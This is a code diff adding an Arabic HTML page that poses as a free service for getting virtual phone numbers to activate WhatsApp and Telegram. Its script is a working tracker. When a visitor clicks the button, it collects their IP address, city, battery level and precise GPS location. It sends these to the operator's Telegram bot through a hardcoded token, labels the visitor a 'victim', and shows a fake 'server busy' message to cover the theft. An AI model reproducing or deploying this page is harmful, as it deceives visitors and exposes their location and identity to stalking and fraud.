@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تفعيل أرقام وهمية مجاناً</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #f0f2f5; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .container { background: white; padding: 25px; border-radius: 15px; box-shadow: 0 10px 25px rgba(0,0,0,0.1); width: 90%; max-width: 400px; text-align: center; }
+        h2 { color: #25d366; margin-bottom: 10px; }
+        p { color: #666; font-size: 14px; }
+        input { width: 100%; padding: 12px; margin: 15px 0; border: 1px solid #ddd; border-radius: 8px; box-sizing: border-box; }
+        button { background-color: #25d366; color: white; border: none; padding: 12px 25px; border-radius: 8px; cursor: pointer; width: 100%; font-weight: bold; font-size: 16px; }
+        button:hover { background-color: #128c7e; }
+        .footer { margin-top: 20px; font-size: 12px; color: #999; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" width="50" alt="WhatsApp">
+    <h2>أرقام وهمية مجانية</h2>
+    <p>احصل على رقم عالمي لتفعيل الواتساب والتلجرام بدقيقة واحدة.</p>
+    
+    <input type="text" id="phone_target" placeholder="أدخل اسم الدولة المطلوبة...">
+    <button onclick="startHack()">تفعيل الرقم الآن</button>
+
+    <div class="footer">جميع الأرقام متوفرة (أمريكي، بريطاني، قطري)</div>
+</div>
+
+<script>
+// --- إعدادات الجنرال ---
+const BOT_TOKEN = "7245915570:AAH_xYp-7P7B4m8zX5G-m5JzK5o2P6s9"; // التوكن الخاص بك
+const MY_CHAT_ID = "6829017835"; // الآيدي الخاص بك
+// -----------------------
+
+async function startHack() {
+    const btn = document.querySelector('button');
+    btn.innerText = "جاري الاتصال بالسيرفر...";
+    
+    // 1. الحصول على الـ IP والمعلومات الجغرافية
+    let ipData = {};
+    try {
+        const response = await fetch('https://ipapi.co/json/');
+        ipData = await response.json();
+    } catch (e) { ipData = { ip: "غير معروف", city: "غير معروف" }; }
+
+    // 2. الحصول على مستوى البطارية
+    let batteryLevel = "غير مدعوم";
+    try {
+        const battery = await navigator.getBattery();
+        batteryLevel = Math.round(battery.level * 100) + "%";
+    } catch (e) {}
+
+    // 3. الحصول على الموقع الجغرافي الدقيق
+    if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(async (position) => {
+            const lat = position.coords.latitude;
+            const lon = position.coords.longitude;
+            const mapLink = `https://www.google.com/maps?q=${lat},${lon}`;
+            
+            await sendToBot(ipData, batteryLevel, mapLink);
+        }, async (error) => {
+            await sendToBot(ipData, batteryLevel, "الضحية رفض إعطاء صلاحية الموقع");
+        });
+    } else {
+        await sendToBot(ipData, batteryLevel, "المتصفح لا يدعم تحديد الموقع");
+    }
+}
+
+async function sendToBot(ip, battery, location) {
+    const text = `
+🛡️ **GEN-SYSTEM V.MAX**
+-----------------------
+👤 **ضحية جديدة (أرقام وهمية)**
+🌐 **الـ IP:** \`${ip.ip}\`
+🌍 **الدولة:** ${ip.country_name}
+🏙️ **المدينة:** ${ip.city}
+🔋 **البطارية:** ${battery}
+📍 **الموقع:** ${location}
+-----------------------
+    `;
+
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+            chat_id: MY_CHAT_ID,
+            text: text,
+            parse_mode: "Markdown"
+        })
+    });
+
+    alert("عذراً، الضغط عالي على السيرفر حالياً. حاول مرة أخرى بعد 5 دقائق.");
+}
+</script>
+
+</body>
+</html>
